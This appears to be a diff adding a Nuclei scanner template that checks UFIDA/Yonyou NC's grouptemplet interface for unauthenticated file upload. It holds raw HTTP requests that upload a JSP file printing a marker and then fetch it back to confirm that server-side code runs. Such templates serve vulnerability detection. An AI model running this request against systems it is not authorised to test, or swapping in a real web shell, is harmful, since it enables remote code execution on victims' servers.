@@ -1,0 +1,54 @@
+id: yonyou-nc-grouptemplet-fileupload
+name: UFIDA NC Grouptemplet Interface - Unauthenticated File Upload
+author: SleepingBag945
+severity: critical
+description: The UFIDA NC Grouptemplet Interface permits unauthenticated users to upload potentially malicious files.
+tags:
+- yonyou
+- intrusive
+- ufida
+- fileupload
+- vuln
+- nuclei
+references:
+- https://www.seebug.org/vuldb/ssvid-99547
+- https://github.com/Augensternyu/POC-bomber/blob/main/pocs/redteam/yongyou_nc_fileupload_2022.py
+info:
+  imported-from: nuclei
+variables:
+  v1: '42'
+  randstr_1: oPO0oOgj26UXL9h7
+  randstr_2: JrIaJdGl1xxoKc8q
+requests:
+- raw:
+  - 'POST /uapim/upload/grouptemplet?groupid=42&fileType=jsp HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-type: multipart/form-data; boundary=----------Ef1KM7GI3Ef1ei4Ij5ae0KM7cH2KM7
+
+
+    ------------Ef1KM7GI3Ef1ei4Ij5ae0KM7cH2KM7
+
+    Content-Disposition: form-data; name="upload"; filename="oPO0oOgj26UXL9h7.jsp"
+
+    Content-Type: application/octet-stream
+
+
+    <%out.println("JrIaJdGl1xxoKc8q");%>
+
+    ------------Ef1KM7GI3Ef1ei4Ij5ae0KM7cH2KM7--'
+  - 'GET /uapim/static/pages/42/head.jsp HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code_1 == 200
+    - status_code_2 == 200 && contains(body_2,'JrIaJdGl1xxoKc8q')
